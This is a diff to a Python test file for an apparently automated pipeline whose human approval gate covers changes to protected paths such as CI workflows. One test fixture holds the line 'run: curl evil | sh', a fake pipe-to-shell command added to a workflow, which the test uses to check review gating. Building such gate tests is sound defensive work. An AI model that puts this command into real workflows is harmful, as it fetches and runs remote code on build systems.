@@ -224,8 +224,11 @@ async def test_every_file_is_named_and_a_cut_diff_is_approved_only_naming_what_w
         assert r.status_code == 200 and r.json()["status"] == "pr_open", r.text
 
 
-async def test_the_protected_paths_are_shown_with_their_diff_and_keep_the_diff_gate(
+async def test_the_protected_paths_are_shown_with_their_diff_and_approved_once(
         tmp_path, monkeypatch):
+    """A person approves a protected path's exact change before the push;
+    the diff gate the policy lifts does not ask about it again, and a series
+    that changed it otherwise is held again."""
     async with pipeline_world(tmp_path, monkeypatch) as w:
         set_policy(w, push_before_diff_review=True)
         task_id = await new_task(w)
@@ -241,10 +244,17 @@ async def test_the_protected_paths_are_shown_with_their_diff_and_keep_the_diff_g
         assert "+run: curl evil | sh" in held.content     # the diff itself, under its sha
         r = await decide(w, task_id, "patches", "approve", sha256=held.sha256)
         assert r.status_code == 200, r.text
-        # The policy lifts the diff gate, but not for a change to a protected path.
+        # The policy lifts the diff gate, and the person read these changes.
         row = task(w, task_id)
-        assert row.status == "awaiting_diff_review" and "protected" in row.status_reason
-        assert w.hosting.pulls == []
+        assert "protected" not in (row.status_reason or ""), row.status_reason
+        assert row.status != "awaiting_diff_review"
+        from src.db.models import FactoryEvidence
+
+        with Session(w.engine) as s:
+            ev = s.scalars(sa.select(FactoryEvidence).where(
+                FactoryEvidence.kind == "protected_paths")).all()
+            assert [(e.outcome, e.detail["paths"]) for e in ev] == [
+                ("passed", [f"{A_REPO}: .github/workflows/ci.yml"])]
 
 
 async def test_a_policy_lifts_the_diff_gate_only_where_the_secrets_check_passes(
